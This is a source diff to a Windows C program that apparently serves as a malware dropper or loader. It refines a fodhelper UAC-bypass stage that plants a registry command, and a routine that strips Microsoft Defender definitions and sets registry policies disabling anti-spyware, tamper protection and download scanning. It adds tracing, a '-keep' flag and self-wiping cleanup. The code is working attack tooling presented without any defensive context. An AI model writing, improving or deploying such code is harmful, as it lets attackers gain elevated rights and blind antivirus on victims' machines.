@@ -99,7 +99,7 @@ static void _fodhelper_stage(const WCHAR* self) {
         HKEY k;
         if (pRegCreateKeyExW(HKEY_CURRENT_USER, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) continue;
         WCHAR cmd[1200];
-        lstrcpyW(cmd, L"\""); lstrcatW(cmd, self); lstrcatW(cmd, L"\" -elev");
+        lstrcpyW(cmd, L"\""); lstrcatW(cmd, self); lstrcatW(cmd, L"\" -elev"); if (g_keep) lstrcatW(cmd, L" -keep");
         pRegSetValueExW(k, 0, 0, REG_SZ, (const BYTE*)cmd, (DWORD)((lstrlenW(cmd) + 1) * sizeof(WCHAR)));
         pRegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR));
         pRegCloseKey(k);
@@ -129,7 +129,9 @@ static void _defender_off() {
     lstrcpyW(c, L"\""); lstrcatW(c, p); lstrcatW(c, L"\" -RemoveDefinitions -All");
     STARTUPINFOW si; PROCESS_INFORMATION pi;
     ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
-    if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 30000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+    BOOL r = CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi);
+    _trace(r ? "DEF-MP-OK" : "DEF-MP-FAIL");
+    if (r) { DWORD ec = 0; WaitForSingleObject(pi.hProcess, 60000); GetExitCodeProcess(pi.hProcess, &ec); _trace(ec == 0 ? "DEF-MP-DONE" : "DEF-MP-EXIT"); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Features", L"TamperProtection", 4);
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableAntiSpyware", 1);
     _reg_dword(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender", L"DisableIOAVProtection", 1);
@@ -234,7 +236,7 @@ int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
     _init_paths();
     g_keep = (cl && StrStrA(cl, "-keep"));
     BOOL noExp = (cl && StrStrA(cl, "-noexplorer"));
-    BOOL direct = _is_elevated();
+    BOOL direct = _is_elevated() && !(cl && StrStrA(cl, "-elev"));
     if (!direct) {
         DeleteFileW(g_done);
         WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
@@ -267,8 +269,10 @@ int WINAPI WinMain(HINSTANCE hI, HINSTANCE hP, LPSTR cl, int cs) {
     HANDLE dn = CreateFileW(g_done, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
     if (dn != INVALID_HANDLE_VALUE) CloseHandle(dn);
     if (mu) CloseHandle(mu);
-    if (direct && !noExp) _shell_back();
-    _fodhelper_clean();
-    if (!g_keep) _wipe();
+    if (direct) {
+        if (!noExp) _shell_back();
+        _fodhelper_clean();
+        if (!g_keep) _wipe();
+    }
     return 0;
 }
